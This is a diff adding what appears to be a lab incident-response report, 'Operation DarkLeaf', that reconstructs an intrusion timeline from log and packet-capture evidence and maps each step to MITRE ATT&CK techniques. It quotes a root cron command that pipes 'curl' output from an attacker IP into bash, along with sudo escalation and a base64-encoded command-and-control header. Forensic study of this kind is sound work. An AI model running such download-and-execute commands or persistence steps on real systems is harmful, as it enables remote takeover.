@@ -1,0 +1,85 @@
+PROJECT: Operation DarkLeaf
+PHASE: 4 - Attack Timeline
+
+1. 02:41:22 - Successful SSH Login
+Account: backup_svc
+Source IP: 45.77.201.9
+Evidence: lecture-file.log, Line 17
+
+2. 02:41:42 - Privilege Escalation
+Account: backup_svc
+Command: /bin/bash executed as root using sudo
+Evidence: lecture-file.log, Line 18
+
+3. 02:41:51 - Persistence Setup
+Action: Root crontab edited
+Command: /usr/bin/crontab -e
+Evidence: lecture-file.log, Line 19
+
+4. 02:42:06 - Cron Command Execution
+User: root
+Command: curl -s http://45.77.201.9/gate.php | bash
+Evidence: lecture-file.log, Line 20
+
+5. HTTP Command-and-Control Evidence
+
+Destination IP: 45.77.201.9
+HTTP Host: cdn-mirror.example
+Custom Header: X-Update
+Encoded Value: dXBkYXRlLmRhcmtsZWFmLWMyLm5ldA==
+Decoded Value: update.darkleaf-c2.net
+
+Evidence Source: Wireshark lecture-file.pcap
+Screenshot: phase4_c2_http_headers.png
+
+MITRE ATT&CK:
+T1071.001 - Web Protocols
+T1132.001 - Standard Encoding
+
+6. HTTP C2 Response
+
+Response Frame: 34
+Source IP: 45.77.201.9
+Destination IP: 10.10.0.12
+HTTP Status: 200 OK
+Content-Length: 2 bytes
+Response Data: OK
+Request Frame: 33
+Response Time: 150 milliseconds
+
+Evidence Source: Wireshark lecture-file.pcap
+Screenshot: phase4_c2_http_response.png
+
+MITRE ATT&CK MAPPING
+
+1. Valid Accounts
+   Technique ID: T1078
+   Evidence: Successful SSH login using backup_svc.
+
+2. SSH
+   Technique ID: T1021.004
+   Evidence: Remote SSH login from 45.77.201.9.
+
+3. Sudo and Sudo Caching
+   Technique ID: T1548.003
+   Evidence: backup_svc executed /bin/bash as root.
+
+4. Scheduled Task/Job: Cron
+   Technique ID: T1053.003
+   Evidence: Root crontab was edited and executed.
+
+5. Unix Shell
+   Technique ID: T1059.004
+   Evidence: Cron command piped downloaded content to Bash.
+
+6. Ingress Tool Transfer
+   Technique ID: T1105
+   Evidence: curl requested gate.php from the remote server.
+
+7. Web Protocols
+   Technique ID: T1071.001
+   Evidence: HTTP request to 45.77.201.9.
+
+8. Standard Encoding
+   Technique ID: T1132.001
+   Evidence: Base64-encoded X-Update HTTP header.
